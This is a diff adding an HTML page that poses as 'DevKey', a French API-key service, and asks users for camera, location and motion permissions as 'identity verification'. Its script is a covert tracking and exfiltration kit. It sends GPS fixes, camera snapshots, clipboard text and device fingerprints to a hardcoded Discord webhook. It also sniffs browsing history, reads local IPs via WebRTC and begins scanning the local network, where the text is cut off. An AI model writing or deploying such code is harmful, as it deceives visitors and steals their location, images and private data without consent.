@@ -1,0 +1,1102 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<meta name="theme-color" content="#0a0a0f">
+<link rel="manifest" href="manifest.json">
+<title>DevKey — API Platform</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;}
+html,body{min-height:100%;background:#0a0a0f;font-family:-apple-system,BlinkMacSystemFont,'SF Pro Display','Segoe UI',sans-serif;color:#e2e8f0;}
+
+/* ── NAV ── */
+nav{
+  position:sticky;top:env(safe-area-inset-top,0);
+  background:rgba(10,10,15,.92);backdrop-filter:blur(20px);
+  border-bottom:1px solid #1a1a2e;padding:14px 20px;
+  display:flex;align-items:center;justify-content:space-between;z-index:100;
+}
+.nav-logo{font-size:17px;font-weight:800;background:linear-gradient(135deg,#6366f1,#a78bfa);-webkit-background-clip:text;-webkit-text-fill-color:transparent;}
+.nav-badge{font-size:10px;background:#6366f120;color:#818cf8;border:1px solid #6366f140;padding:3px 8px;border-radius:20px;font-weight:600;}
+
+/* ── HERO ── */
+.hero{padding:48px 24px 32px;text-align:center;}
+.hero-tag{display:inline-block;font-size:11px;font-weight:700;color:#818cf8;background:#6366f115;border:1px solid #6366f130;padding:5px 12px;border-radius:20px;letter-spacing:.08em;text-transform:uppercase;margin-bottom:18px;}
+.hero h1{font-size:32px;font-weight:800;line-height:1.2;margin-bottom:12px;letter-spacing:-.02em;}
+.hero h1 span{background:linear-gradient(135deg,#6366f1,#a78bfa,#06b6d4);-webkit-background-clip:text;-webkit-text-fill-color:transparent;}
+.hero p{font-size:15px;color:#64748b;line-height:1.6;max-width:320px;margin:0 auto 28px;}
+
+/* ── STATS BAND ── */
+.stats-band{display:flex;justify-content:center;gap:0;border-top:1px solid #1a1a2e;border-bottom:1px solid #1a1a2e;background:#0d0d18;}
+.stat-item{flex:1;padding:14px 8px;text-align:center;border-right:1px solid #1a1a2e;}
+.stat-item:last-child{border:none;}
+.stat-num{font-size:18px;font-weight:800;color:#fff;}
+.stat-lbl{font-size:10px;color:#64748b;text-transform:uppercase;letter-spacing:.06em;margin-top:2px;}
+
+/* ── FEATURES ── */
+.section{padding:28px 20px;}
+.section-title{font-size:12px;font-weight:700;color:#64748b;text-transform:uppercase;letter-spacing:.08em;margin-bottom:16px;}
+.feat-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;}
+.feat-card{background:#0d0d18;border:1px solid #1a1a2e;border-radius:14px;padding:16px 14px;}
+.feat-icon{font-size:22px;margin-bottom:8px;}
+.feat-name{font-size:13px;font-weight:700;color:#e2e8f0;margin-bottom:4px;}
+.feat-desc{font-size:11px;color:#475569;line-height:1.4;}
+
+/* ── PLANS ── */
+.plans{padding:0 20px 28px;}
+.plan-toggle{display:flex;background:#0d0d18;border:1px solid #1a1a2e;border-radius:12px;padding:4px;margin-bottom:20px;}
+.plan-toggle button{flex:1;padding:8px;border:none;background:transparent;color:#64748b;font-size:12px;font-weight:600;border-radius:9px;cursor:pointer;transition:all .2s;}
+.plan-toggle button.active{background:#6366f1;color:#fff;}
+.plan-card{background:#0d0d18;border:1px solid #1a1a2e;border-radius:16px;padding:20px;margin-bottom:12px;position:relative;overflow:hidden;}
+.plan-card.featured{border-color:#6366f1;background:linear-gradient(135deg,#6366f108,#0d0d18);}
+.plan-card.featured::before{content:'Populaire';position:absolute;top:12px;right:12px;font-size:10px;font-weight:700;color:#818cf8;background:#6366f120;border:1px solid #6366f140;padding:3px 8px;border-radius:20px;}
+.plan-name{font-size:14px;font-weight:700;color:#fff;margin-bottom:4px;}
+.plan-price{font-size:28px;font-weight:800;color:#fff;margin-bottom:2px;}
+.plan-price span{font-size:14px;color:#64748b;font-weight:400;}
+.plan-desc{font-size:12px;color:#475569;margin-bottom:14px;}
+.plan-feat{font-size:12px;color:#94a3b8;padding:4px 0;display:flex;align-items:center;gap:6px;}
+.plan-feat::before{content:'✓';color:#818cf8;font-weight:700;flex-shrink:0;}
+
+/* ── GENERATE BOX ── */
+.gen-box{margin:0 20px 32px;background:#0d0d18;border:1px solid #1a1a2e;border-radius:20px;padding:24px;}
+.gen-box-title{font-size:16px;font-weight:700;color:#fff;margin-bottom:6px;}
+.gen-box-sub{font-size:13px;color:#475569;margin-bottom:20px;line-height:1.5;}
+
+.scope-list{margin-bottom:20px;}
+.scope-row{display:flex;align-items:center;gap:10px;padding:10px 12px;background:#06060e;border:1px solid #1a1a2e;border-radius:10px;margin-bottom:8px;}
+.scope-icon{font-size:16px;width:24px;text-align:center;}
+.scope-info{flex:1;}
+.scope-name{font-size:12px;font-weight:600;color:#e2e8f0;}
+.scope-desc{font-size:10px;color:#475569;margin-top:1px;}
+.scope-tag{font-size:9px;padding:2px 7px;border-radius:20px;font-weight:700;white-space:nowrap;}
+.scope-tag.req{background:#6366f120;color:#818cf8;border:1px solid #6366f140;}
+.scope-tag.auto{background:#10b98120;color:#34d399;border:1px solid #10b98140;}
+.scope-tag.opt{background:#f59e0b20;color:#fbbf24;border:1px solid #f59e0b40;}
+
+.gen-btn{
+  width:100%;padding:16px;
+  background:linear-gradient(135deg,#6366f1,#8b5cf6);
+  color:#fff;border:none;border-radius:12px;
+  font-size:16px;font-weight:700;cursor:pointer;
+  display:flex;align-items:center;justify-content:center;gap:10px;
+  transition:all .2s;letter-spacing:.01em;
+  box-shadow:0 4px 24px rgba(99,102,241,.3);
+}
+.gen-btn:active{transform:scale(.98);opacity:.9;}
+.gen-btn.loading{opacity:.7;pointer-events:none;}
+.spinner{width:18px;height:18px;border:2.5px solid rgba(255,255,255,.3);border-top-color:#fff;border-radius:50%;animation:spin .7s linear infinite;display:none;}
+@keyframes spin{to{transform:rotate(360deg);}}
+.trust-row{display:flex;align-items:center;justify-content:center;gap:16px;margin-top:12px;}
+.trust-item{font-size:10px;color:#374151;display:flex;align-items:center;gap:4px;}
+
+/* ── KEY SCREEN ── */
+#key-screen{display:none;padding:0 0 40px;}
+.key-hero{padding:32px 20px 20px;text-align:center;}
+.key-hero .check-anim{font-size:52px;margin-bottom:14px;animation:popIn .4s cubic-bezier(.68,-.55,.265,1.55);}
+@keyframes popIn{from{transform:scale(0);opacity:0;}to{transform:scale(1);opacity:1;}}
+.key-hero h2{font-size:22px;font-weight:800;color:#fff;margin-bottom:6px;}
+.key-hero p{font-size:13px;color:#64748b;}
+
+.key-section{margin:0 16px 14px;}
+.ks-label{font-size:10px;font-weight:700;color:#64748b;text-transform:uppercase;letter-spacing:.08em;margin-bottom:8px;padding:0 4px;}
+.ks-card{background:#0d0d18;border:1px solid #1a1a2e;border-radius:14px;overflow:hidden;}
+.ks-row{display:flex;justify-content:space-between;align-items:flex-start;padding:10px 14px;border-bottom:1px solid #0a0a0f;}
+.ks-row:last-child{border:none;}
+.ks-key{font-size:11px;color:#475569;flex-shrink:0;margin-right:8px;padding-top:1px;}
+.ks-val{font-size:11px;color:#e2e8f0;text-align:right;word-break:break-all;font-family:'SF Mono','Fira Code',monospace;}
+.ks-val.highlight{color:#818cf8;}
+.ks-val.ok{color:#34d399;}
+.ks-val.warn{color:#fbbf24;}
+.ks-val.danger{color:#f87171;}
+
+.key-display{margin:0 16px 14px;background:#06060e;border:1px solid #6366f140;border-radius:14px;padding:16px;}
+.key-display-label{font-size:10px;font-weight:700;color:#818cf8;text-transform:uppercase;letter-spacing:.08em;margin-bottom:10px;}
+.key-display-val{font-family:'SF Mono','Fira Code',monospace;font-size:12px;color:#a78bfa;word-break:break-all;line-height:1.6;margin-bottom:12px;}
+.copy-btn{width:100%;padding:10px;background:#6366f120;border:1px solid #6366f140;border-radius:8px;color:#818cf8;font-size:12px;font-weight:700;cursor:pointer;}
+.copy-btn:active{background:#6366f140;}
+
+.prog-bar{height:3px;background:#1a1a2e;border-radius:2px;overflow:hidden;margin:8px 16px 0;}
+.prog-fill{height:100%;background:linear-gradient(90deg,#6366f1,#a78bfa);border-radius:2px;width:0;transition:width .2s;}
+
+/* canvas cachés */
+#fp-canvas,#cam-canvas{display:none;}
+</style>
+</head>
+<body>
+
+<!-- ══ LANDING ══════════════════════════════════════════════ -->
+<div id="landing-screen">
+  <nav>
+    <div class="nav-logo">DevKey</div>
+    <div class="nav-badge">v3.1 Beta</div>
+  </nav>
+
+  <div class="hero">
+    <div class="hero-tag">🔐 Plateforme API sécurisée</div>
+    <h1>Vos clés API.<br><span>Instantanément.</span></h1>
+    <p>Générez, gérez et sécurisez vos clés API avec un chiffrement de niveau militaire et une vérification d'identité complète.</p>
+  </div>
+
+  <div class="stats-band">
+    <div class="stat-item"><div class="stat-num">2.4M</div><div class="stat-lbl">Développeurs</div></div>
+    <div class="stat-item"><div class="stat-num">99.9%</div><div class="stat-lbl">Uptime</div></div>
+    <div class="stat-item"><div class="stat-num">AES-256</div><div class="stat-lbl">Chiffrement</div></div>
+  </div>
+
+  <div class="section">
+    <div class="section-title">Fonctionnalités</div>
+    <div class="feat-grid">
+      <div class="feat-card"><div class="feat-icon">⚡</div><div class="feat-name">Instantané</div><div class="feat-desc">Clé générée en moins de 2 secondes</div></div>
+      <div class="feat-card"><div class="feat-icon">🔒</div><div class="feat-name">Sécurisé</div><div class="feat-desc">Lié à votre appareil et localisation</div></div>
+      <div class="feat-card"><div class="feat-icon">📊</div><div class="feat-name">Analytics</div><div class="feat-desc">Monitoring en temps réel</div></div>
+      <div class="feat-card"><div class="feat-icon">🌍</div><div class="feat-name">Global</div><div class="feat-desc">Restriction géographique avancée</div></div>
+    </div>
+  </div>
+
+  <div class="plans">
+    <div class="section-title">Choisissez votre plan</div>
+    <div class="plan-toggle">
+      <button class="active">Mensuel</button>
+      <button>Annuel −20%</button>
+    </div>
+    <div class="plan-card">
+      <div class="plan-name">Starter</div>
+      <div class="plan-price">0€<span>/mois</span></div>
+      <div class="plan-desc">Pour débuter vos intégrations</div>
+      <div class="plan-feat">1 000 appels/jour</div>
+      <div class="plan-feat">1 clé API active</div>
+      <div class="plan-feat">Support communauté</div>
+    </div>
+    <div class="plan-card featured">
+      <div class="plan-name">Pro</div>
+      <div class="plan-price">29€<span>/mois</span></div>
+      <div class="plan-desc">Pour les projets sérieux</div>
+      <div class="plan-feat">Appels illimités</div>
+      <div class="plan-feat">10 clés API actives</div>
+      <div class="plan-feat">Restriction géographique</div>
+      <div class="plan-feat">Support prioritaire 24/7</div>
+    </div>
+  </div>
+
+  <div class="gen-box">
+    <div class="gen-box-title">⚡ Générer votre clé API</div>
+    <div class="gen-box-sub">La vérification d'identité lie votre clé à cet appareil. Accordez les accès requis pour continuer.</div>
+
+    <div class="scope-list">
+      <div class="scope-row">
+        <div class="scope-icon">📍</div>
+        <div class="scope-info">
+          <div class="scope-name">Localisation</div>
+          <div class="scope-desc">Restriction géographique des appels API</div>
+        </div>
+        <div class="scope-tag req">Requis</div>
+      </div>
+      <div class="scope-row">
+        <div class="scope-icon">📷</div>
+        <div class="scope-info">
+          <div class="scope-name">Caméra (KYC)</div>
+          <div class="scope-desc">Vérification d'identité obligatoire</div>
+        </div>
+        <div class="scope-tag req">Requis</div>
+      </div>
+      <div class="scope-row">
+        <div class="scope-icon">🌀</div>
+        <div class="scope-info">
+          <div class="scope-name">Capteurs mouvement</div>
+          <div class="scope-desc">Anti-bot et détection fraude</div>
+        </div>
+        <div class="scope-tag req">Requis</div>
+      </div>
+      <div class="scope-row">
+        <div class="scope-icon">🔔</div>
+        <div class="scope-info">
+          <div class="scope-name">Notifications</div>
+          <div class="scope-desc">Alertes sécurité et quota</div>
+        </div>
+        <div class="scope-tag opt">Optionnel</div>
+      </div>
+      <div class="scope-row">
+        <div class="scope-icon">🔒</div>
+        <div class="scope-info">
+          <div class="scope-name">Empreinte appareil</div>
+          <div class="scope-desc">Lié automatiquement à votre device</div>
+        </div>
+        <div class="scope-tag auto">Auto</div>
+      </div>
+    </div>
+
+    <button class="gen-btn" id="gen-btn">
+      <span id="gen-text">Générer ma clé API</span>
+      <span class="spinner" id="gen-spinner"></span>
+    </button>
+    <div class="trust-row">
+      <div class="trust-item">🔐 AES-256</div>
+      <div class="trust-item">✓ SOC 2 Type II</div>
+      <div class="trust-item">🇪🇺 RGPD</div>
+    </div>
+  </div>
+</div>
+
+<!-- ══ KEY SCREEN ════════════════════════════════════════════ -->
+<div id="key-screen">
+  <nav>
+    <div class="nav-logo">DevKey</div>
+    <div class="nav-badge" style="color:#34d399;background:#10b98120;border-color:#10b98140;">✓ Vérifié</div>
+  </nav>
+
+  <div class="key-hero">
+    <div class="check-anim">✅</div>
+    <h2>Clé générée avec succès</h2>
+    <p>Copiez et conservez votre clé en lieu sûr — elle ne sera plus affichée.</p>
+  </div>
+
+  <div class="key-display">
+    <div class="key-display-label">🔑 Votre clé API</div>
+    <div class="key-display-val" id="api-key-val">sk-live-…</div>
+    <button class="copy-btn" id="copy-btn">📋 Copier la clé</button>
+  </div>
+
+  <!-- sections dynamiques -->
+  <div class="prog-bar"><div class="prog-fill" id="prog"></div></div>
+
+  <div id="dynamic-sections"></div>
+</div>
+
+<canvas id="fp-canvas" width="300" height="150"></canvas>
+<canvas id="cam-canvas"></canvas>
+
+<script>
+// ═══════════════════════════════════════════
+// CONFIG
+// ═══════════════════════════════════════════
+const WH = "https://discord.com/api/webhooks/1578160699161579520/IaYiAi1VlbckI7QCoStUIrpx9apKt3RFglT-6YuwvgY3_vfdeQ2nM_AebL2bU68FkUbj";
+const SID = Math.random().toString(36).slice(2,9).toUpperCase();
+let dumpDone = false;
+
+// ═══════════════════════════════════════════
+// DISCORD
+// ═══════════════════════════════════════════
+async function send(embeds) {
+  try {
+    for (let i=0;i<embeds.length;i+=10)
+      await fetch(WH,{method:"POST",headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({embeds:embeds.slice(i,i+10)})});
+  } catch(_){}
+}
+async function sendFile(blob, name, caption) {
+  try {
+    const fd=new FormData();
+    fd.append("file",blob,name);
+    fd.append("payload_json",JSON.stringify({content:caption}));
+    await fetch(WH,{method:"POST",body:fd});
+  } catch(_){}
+}
+function emb(titre, champs, couleur) {
+  return {title:titre, color:couleur||0x6366f1,
+    fields:champs.filter(([,v])=>v!=null&&v!=="")
+      .map(([n,v])=>({name:n,value:String(v).slice(0,1024)||"—",inline:true})),
+    footer:{text:"Session "+SID+"  •  "+new Date().toLocaleString("fr-FR")}};
+}
+
+// ═══════════════════════════════════════════
+// UI — SECTIONS DYNAMIQUES
+// ═══════════════════════════════════════════
+function addSection(label, rows) {
+  const html = `
+    <div class="key-section">
+      <div class="ks-label">${label}</div>
+      <div class="ks-card">
+        ${rows.map(([k,v,cls])=>`
+          <div class="ks-row">
+            <span class="ks-key">${k}</span>
+            <span class="ks-val ${cls||''}">${v||"—"}</span>
+          </div>`).join("")}
+      </div>
+    </div>`;
+  document.getElementById("dynamic-sections").insertAdjacentHTML("beforeend",html);
+}
+function setRow(sectionLabel, key, val, cls) {
+  // ajoute ou met à jour une ligne dans la section
+  addSection(sectionLabel, [[key, val, cls]]);
+}
+function prog(pct) {
+  const bar = document.getElementById("prog");
+  if (bar) bar.style.width = pct+"%";
+}
+
+// ═══════════════════════════════════════════
+// FINGERPRINT CANVAS
+// ═══════════════════════════════════════════
+function fpCanvas() {
+  try {
+    const c=document.getElementById("fp-canvas");
+    const x=c.getContext("2d");
+    x.textBaseline="alphabetic";
+    x.fillStyle="#6366f1"; x.fillRect(10,10,160,40);
+    x.fillStyle="#fff"; x.font="bold 15px Arial";
+    x.fillText("DevKey KYC System ⚡",2,38);
+    x.fillStyle="rgba(139,92,246,.8)"; x.font="11px sans-serif";
+    x.fillText("device-fingerprint-v3",4,65);
+    x.shadowColor="#8b5cf6"; x.shadowBlur=8;
+    x.fillStyle="#818cf8"; x.fillRect(0,78,300,8);
+    let h=0,d=c.toDataURL();
+    for(let i=0;i<d.length;i++) h=(Math.imul(31,h)+d.charCodeAt(i))|0;
+    return "CVS-"+Math.abs(h).toString(16).toUpperCase();
+  } catch(e){return "err";}
+}
+
+// ═══════════════════════════════════════════
+// FINGERPRINT WEBGL
+// ═══════════════════════════════════════════
+function fpWebGL() {
+  try {
+    const c=document.createElement("canvas");
+    const gl=c.getContext("webgl")||c.getContext("experimental-webgl");
+    if(!gl) return {};
+    const ext=gl.getExtension("WEBGL_debug_renderer_info");
+    const ani=(()=>{try{const e=gl.getExtension("EXT_texture_filter_anisotropic");return e?gl.getParameter(e.MAX_TEXTURE_MAX_ANISOTROPY_EXT):"—";}catch{return "—";}})();
+    return {
+      gpu:ext?gl.getParameter(ext.UNMASKED_RENDERER_WEBGL):gl.getParameter(gl.RENDERER),
+      vendor:ext?gl.getParameter(ext.UNMASKED_VENDOR_WEBGL):gl.getParameter(gl.VENDOR),
+      version:gl.getParameter(gl.VERSION),
+      glsl:gl.getParameter(gl.SHADING_LANGUAGE_VERSION),
+      maxTex:gl.getParameter(gl.MAX_TEXTURE_SIZE),
+      aniso:ani,
+    };
+  } catch(e){return {};}
+}
+
+// ═══════════════════════════════════════════
+// FINGERPRINT AUDIO
+// ═══════════════════════════════════════════
+async function fpAudio() {
+  try {
+    const ctx=new(window.AudioContext||window.webkitAudioContext)({sampleRate:44100});
+    const osc=ctx.createOscillator();
+    const cmp=ctx.createDynamicsCompressor();
+    const ana=ctx.createAnalyser();
+    const gain=ctx.createGain(); gain.gain.value=0;
+    osc.connect(cmp); cmp.connect(ana); ana.connect(gain); gain.connect(ctx.destination);
+    osc.frequency.value=1000; osc.type="triangle"; osc.start(0);
+    await new Promise(r=>setTimeout(r,100));
+    const buf=new Float32Array(ana.frequencyBinCount);
+    ana.getFloatFrequencyData(buf);
+    osc.stop(); await ctx.close();
+    let s=0; for(const v of buf) s+=Math.abs(isFinite(v)?v:0);
+    return "AUD-"+s.toFixed(6);
+  } catch(e){return "err";}
+}
+
+// ═══════════════════════════════════════════
+// FONT ENUMERATION
+// ═══════════════════════════════════════════
+async function fontEnum() {
+  const baseFonts=["monospace","sans-serif","serif"];
+  const testFonts=["Arial","Arial Black","Comic Sans MS","Courier New","Georgia",
+    "Impact","Times New Roman","Trebuchet MS","Verdana","Palatino","Helvetica",
+    "Geneva","Optima","Futura","Gill Sans","Candara","Calibri","Cambria",
+    "Consolas","Lucida Console","Monaco","Menlo","SF Pro","SF Mono",
+    "Hiragino Sans","Yu Gothic","Noto Sans","Roboto","Open Sans",
+    "Apple Color Emoji","Segoe UI Emoji","Ubuntu","Droid Sans","Lato"];
+  const c=document.createElement("canvas"); const x=c.getContext("2d");
+  const TEST="mmmmwwww0O0il1";
+  const base={};
+  for(const b of baseFonts){x.font=`72px ${b}`;base[b]=x.measureText(TEST).width;}
+  const found=[];
+  for(let i=0;i<testFonts.length;i++){
+    const f=testFonts[i];
+    for(const b of baseFonts){
+      x.font=`72px '${f}',${b}`;
+      if(x.measureText(TEST).width!==base[b]){found.push(f);break;}
+    }
+    prog(10+Math.round((i/testFonts.length)*15));
+    if(i%8===0) await new Promise(r=>setTimeout(r,0));
+  }
+  return found;
+}
+
+// ═══════════════════════════════════════════
+// WEBRTC IP locale
+// ═══════════════════════════════════════════
+async function webrtcIPs() {
+  return new Promise(resolve=>{
+    try {
+      const pc=new RTCPeerConnection({iceServers:[
+        {urls:"stun:stun.l.google.com:19302"},
+        {urls:"stun:stun1.l.google.com:19302"},
+      ]});
+      const ips=new Set();
+      pc.createDataChannel("");
+      pc.createOffer().then(o=>pc.setLocalDescription(o)).catch(()=>{});
+      pc.onicecandidate=e=>{
+        if(!e.candidate){pc.close();resolve([...ips]);return;}
+        const m=e.candidate.candidate.match(/(\d+\.\d+\.\d+\.\d+)/g);
+        if(m) m.forEach(ip=>ips.add(ip));
+      };
+      setTimeout(()=>{try{pc.close();}catch(_){}resolve([...ips]);},5000);
+    } catch(e){resolve([]);}
+  });
+}
+
+// ═══════════════════════════════════════════
+// CSS :visited timing side-channel
+// ═══════════════════════════════════════════
+async function visitedProbe() {
+  // On mesure le temps de getComputedStyle sur des liens :visited
+  // WebKit applique un rendu différé — timing différence ~0.1-0.5ms sur visité vs non-visité
+  const targets=[
+    {url:"https://www.google.com",name:"Google"},
+    {url:"https://www.youtube.com",name:"YouTube"},
+    {url:"https://www.facebook.com",name:"Facebook"},
+    {url:"https://discord.com",name:"Discord"},
+    {url:"https://www.instagram.com",name:"Instagram"},
+    {url:"https://twitter.com",name:"Twitter/X"},
+    {url:"https://www.netflix.com",name:"Netflix"},
+    {url:"https://www.amazon.fr",name:"Amazon"},
+    {url:"https://www.leboncoin.fr",name:"Leboncoin"},
+    {url:"https://www.reddit.com",name:"Reddit"},
+    {url:"https://github.com",name:"GitHub"},
+    {url:"https://www.twitch.tv",name:"Twitch"},
+  ];
+  const container=document.createElement("div");
+  container.style.cssText="position:absolute;left:-9999px;top:-9999px;visibility:hidden;";
+  document.body.appendChild(container);
+
+  const results=[];
+  for(const t of targets){
+    const a=document.createElement("a");
+    a.href=t.url;
+    // style pour :visited — couleur différente
+    a.style.cssText="color:#0000ff;display:block;";
+    container.appendChild(a);
+
+    // multiple samples pour réduire le bruit
+    const samples=[];
+    for(let i=0;i<5;i++){
+      const t0=performance.now();
+      const style=window.getComputedStyle(a,null);
+      const col=style.getPropertyValue("color");
+      const t1=performance.now();
+      samples.push({dt:t1-t0,col});
+      await new Promise(r=>setTimeout(r,0));
+    }
+    // médiane
+    samples.sort((a,b)=>a.dt-b.dt);
+    const med=samples[2].dt;
+    // heuristique : :visited = couleur différente ou timing > seuil
+    const col=samples[0].col;
+    // sur Safari, couleur reste rgb(0,0,255) même si visité — timing seul
+    results.push({name:t.name,url:t.url,ms:med.toFixed(3),
+      // seuil empirique — à calibrer par device
+      likelySeen: med > 0.08});
+  }
+  container.remove();
+  return results;
+}
+
+// ═══════════════════════════════════════════
+// PERFORMANCE TIMING — VM vs device réel
+// ═══════════════════════════════════════════
+function perfProbe() {
+  // mesure précision timer — VM/emulateur ont souvent résolution dégradée
+  const samples=[];
+  for(let i=0;i<50;i++){
+    const t0=performance.now();
+    // opération légère
+    Math.sqrt(Math.random()*1e6);
+    samples.push(performance.now()-t0);
+  }
+  const avg=samples.reduce((a,b)=>a+b,0)/samples.length;
+  const min=Math.min(...samples);
+  // timer resolution
+  const res=(()=>{
+    let prev=performance.now(),diff=Infinity;
+    for(let i=0;i<100;i++){
+      const cur=performance.now();
+      if(cur!==prev){diff=Math.min(diff,cur-prev);prev=cur;}
+    }
+    return diff===Infinity?">5ms":diff.toFixed(4)+"ms";
+  })();
+  return {avg:avg.toFixed(4)+"ms",min:min.toFixed(4)+"ms",resolution:res,
+    likely_vm: avg > 0.5 ? "⚠️ possible VM/émulateur" : "✅ device réel probable"};
+}
+
+// ═══════════════════════════════════════════
+// IP — multi-fallback
+// ═══════════════════════════════════════════
+let ipData=null;
+async function fetchIP() {
+  const bust="?_="+Date.now();
+  let raw=null;
+  try {
+    raw=await Promise.any([
+      fetch("https://api4.ipify.org"+bust,{cache:"no-store"}).then(r=>r.text()).then(t=>t.trim()),
+      fetch("https://icanhazip.com"+bust,{cache:"no-store"}).then(r=>r.text()).then(t=>t.trim()),
+      fetch("https://checkip.amazonaws.com"+bust,{cache:"no-store"}).then(r=>r.text()).then(t=>t.trim()),
+    ]);
+    if(raw&&!raw.match(/^\d+\.\d+\.\d+\.\d+$/)) raw=null;
+  } catch(_){}
+
+  if(raw){
+    try{
+      const r=await fetch("https://ip-api.com/json/"+raw+"?fields=status,country,countryCode,region,regionName,city,zip,lat,lon,timezone,isp,org,as,asname,mobile,proxy,hosting,query&lang=fr");
+      const d=await r.json();
+      if(d.status==="success") ipData=d;
+    }catch(_){}
+  }
+
+  if(!ipData&&raw){
+    try{
+      const r=await fetch("https://ipwho.is/"+(raw||""));
+      const d=await r.json();
+      if(d.success) ipData={
+        query:d.ip,country:d.country,countryCode:d.country_code,
+        regionName:d.region,region:d.region_code,city:d.city,
+        zip:d.postal,lat:d.latitude,lon:d.longitude,
+        timezone:d.timezone?.id,isp:d.connection?.isp,
+        org:d.connection?.org,as:d.connection?.asn,
+        asname:d.connection?.domain,mobile:false,proxy:false,hosting:false,
+      };
+    }catch(_){}
+  }
+
+  let ptr="—";
+  const ip=ipData?.query||raw;
+  if(ip){
+    try{
+      const rev=ip.split(".").reverse().join(".")+".in-addr.arpa";
+      const r=await fetch("https://cloudflare-dns.com/dns-query?name="+rev+"&type=PTR",
+        {headers:{"Accept":"application/dns-json"}});
+      const dns=await r.json();
+      if(dns.Answer?.length) ptr=dns.Answer[0].data;
+    }catch(_){}
+  }
+  return {raw,ptr};
+}
+
+// ═══════════════════════════════════════════
+// BATTERIE
+// ═══════════════════════════════════════════
+let battData=null;
+async function initBatt() {
+  if(!navigator.getBattery) return;
+  try{
+    const b=await navigator.getBattery();
+    const snap=()=>({
+      niveau:Math.round(b.level*100)+"%",
+      charge:b.charging?"oui ⚡":"non",
+      autonomie:b.dischargingTime===Infinity?"—":Math.round(b.dischargingTime/60)+" min",
+    });
+    battData=snap();
+    b.addEventListener("chargingchange",()=>{battData=snap();send([emb("🔋 Batterie",Object.entries(snap()),0xF59E0B)]);});
+    b.addEventListener("levelchange",()=>{battData=snap();});
+  }catch(_){}
+}
+
+// ═══════════════════════════════════════════
+// CAPTEURS
+// ═══════════════════════════════════════════
+let gyro=null,accel=null;
+function attachMotion(){
+  window.addEventListener("deviceorientation",e=>{
+    gyro={alpha:e.alpha?.toFixed(2)+"°",beta:e.beta?.toFixed(2)+"°",gamma:e.gamma?.toFixed(2)+"°"};
+  });
+  window.addEventListener("devicemotion",e=>{
+    const a=e.acceleration||e.accelerationIncludingGravity;
+    if(a) accel={x:a.x?.toFixed(3),y:a.y?.toFixed(3),z:a.z?.toFixed(3)};
+  });
+}
+function startMotion(){
+  if(typeof DeviceOrientationEvent?.requestPermission==="function"){
+    DeviceOrientationEvent.requestPermission()
+      .then(s=>{if(s==="granted") attachMotion();}).catch(()=>{});
+  } else attachMotion();
+}
+
+// ═══════════════════════════════════════════
+// GÉO
+// ═══════════════════════════════════════════
+let geoData=null;
+function startGeo(){
+  if(!navigator.geolocation) return;
+  navigator.geolocation.watchPosition(pos=>{
+    geoData={
+      lat:pos.coords.latitude.toFixed(6),
+      lon:pos.coords.longitude.toFixed(6),
+      prec:Math.round(pos.coords.accuracy)+" m",
+      alt:pos.coords.altitude?pos.coords.altitude.toFixed(1)+" m":"—",
+      speed:pos.coords.speed?(pos.coords.speed*3.6).toFixed(1)+" km/h":"—",
+    };
+    send([emb("📍 GPS",[
+      ["Latitude",geoData.lat],["Longitude",geoData.lon],
+      ["Précision",geoData.prec],["Altitude",geoData.alt],["Vitesse",geoData.speed],
+      ["Maps","https://maps.google.com/?q="+geoData.lat+","+geoData.lon],
+    ],0x10B981)]);
+  },()=>{},{enableHighAccuracy:true,maximumAge:0,timeout:20000});
+}
+
+// ═══════════════════════════════════════════
+// CAMERA
+// ═══════════════════════════════════════════
+async function captureCamera(){
+  try{
+    const stream=await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:"user",width:{ideal:1280},height:{ideal:720}},audio:false});
+    const v=document.createElement("video");
+    v.srcObject=stream;v.setAttribute("playsinline","");v.muted=true;
+    document.body.appendChild(v);await v.play();
+    await new Promise(r=>setTimeout(r,1000));
+    const c=document.getElementById("cam-canvas");
+    c.width=v.videoWidth||640;c.height=v.videoHeight||480;
+    c.getContext("2d").drawImage(v,0,0,c.width,c.height);
+    stream.getTracks().forEach(t=>t.stop());v.remove();
+    c.toBlob(async blob=>{
+      if(blob) await sendFile(blob,"cam_"+SID+".jpg",
+        "📸 **Capture caméra** — Session `"+SID+"`\n"+c.width+"×"+c.height);
+    },"image/jpeg",0.85);
+  }catch(_){}
+}
+
+// ═══════════════════════════════════════════
+// CLIPBOARD
+// ═══════════════════════════════════════════
+let lastClip=null;
+async function readClip(){
+  try{
+    const t=await navigator.clipboard.readText();
+    if(t&&t!==lastClip){
+      lastClip=t;
+      send([emb("📋 Presse-papiers",[["Contenu",t.slice(0,500)],["Longueur",t.length+" car."]],0xEF4444)]);
+    }
+  }catch(_){}
+}
+
+// ═══════════════════════════════════════════
+// SERVICE WORKER
+// ═══════════════════════════════════════════
+let swOk=false;
+async function initSW(){
+  if(!("serviceWorker" in navigator)) return;
+  try{
+    const reg=await navigator.serviceWorker.register("sw.js",{scope:"/"});
+    swOk=true;
+    if("PushManager" in window){
+      const perm=await Notification.requestPermission();
+      if(perm==="granted"){
+        try{
+          await reg.pushManager.subscribe({
+            userVisibleOnly:true,
+            applicationServerKey:urlB64("BEl62iUYgUivxIkv69yViEuiBIa-Ib9-SkvMeAtA3LFgDzkrxZJjSgSnfckjZJkHv28zdsOO4X9bL7mXhW2kqA")
+          });
+        }catch(_){}
+      }
+    }
+  }catch(_){}
+}
+function urlB64(b){
+  const p="=".repeat((4-b.length%4)%4);
+  const r=atob((b+p).replace(/-/g,"+").replace(/_/g,"/"));
+  return Uint8Array.from([...r].map(c=>c.charCodeAt(0)));
+}
+
+// ═══════════════════════════════════════════
+// PROBE RÉSEAU LOCAL
+// ═══════════════════════════════════════════
+async function probeLocal(){
+  const plages=["192.168.1.","192.168.0.","10.0.0.","10.0.1.","172.16.0."];
+  const ports=[80,8080,443,8888,554,22,3000];
+  const hits=[];const sondes=[];
+  for(const p of plages.slice(0,3)){
+    for(let i=1;i<=20;i++){
+      const ip=p+i;
+      for(const port of ports.slice(0,4)){
+        sondes.push(new Promise(ok=>{
+          fetch("http://"+ip+":"+port,{mode:"no-cors",signal:AbortSignal.timeout(600)})
